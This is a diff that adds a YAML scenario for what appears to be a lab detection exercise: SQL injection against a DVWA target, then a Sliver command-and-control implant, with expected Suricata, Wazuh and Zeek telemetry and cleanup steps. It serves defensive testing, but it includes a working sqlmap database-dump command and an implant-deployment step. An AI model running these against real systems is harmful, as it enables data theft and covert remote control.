@@ -1,0 +1,16 @@
+id: web-sqli-to-c2
+name: "Web Sqli To C2"
+mitre_techniques: [T1190,T1071.001]
+target: "metasploitable 10.10.20.10 DVWA/JuiceShop -> kali Sliver"
+prerequisites: {attack_tier: basic, detect_tier: basic}
+steps:
+  - {type: atomic, ref: "T1190", command: "sqlmap -u http://10.10.20.10/dvwa/vulnerabilities/sqli/ --batch --dump (lab creds)"}
+  - {type: caldera, ref: "c2", command: "Start Sliver listener on kali, deploy implant to target, beacon"}
+expected_telemetry:
+  - "Suricata SQLi alert placeholder"
+  - "Wazuh web access log SQLi pattern"
+  - "Zeek http.log + conn.log beacon periodicity"
+cleanup:
+  - "Remove artifacts/implants created; rotate lab creds if dumped"
+  - "labctl reset --node <target> if state polluted"
+safety: "Isolated lab only. Runner dry-run by default; --execute requires LAB_CONFIRM=1."
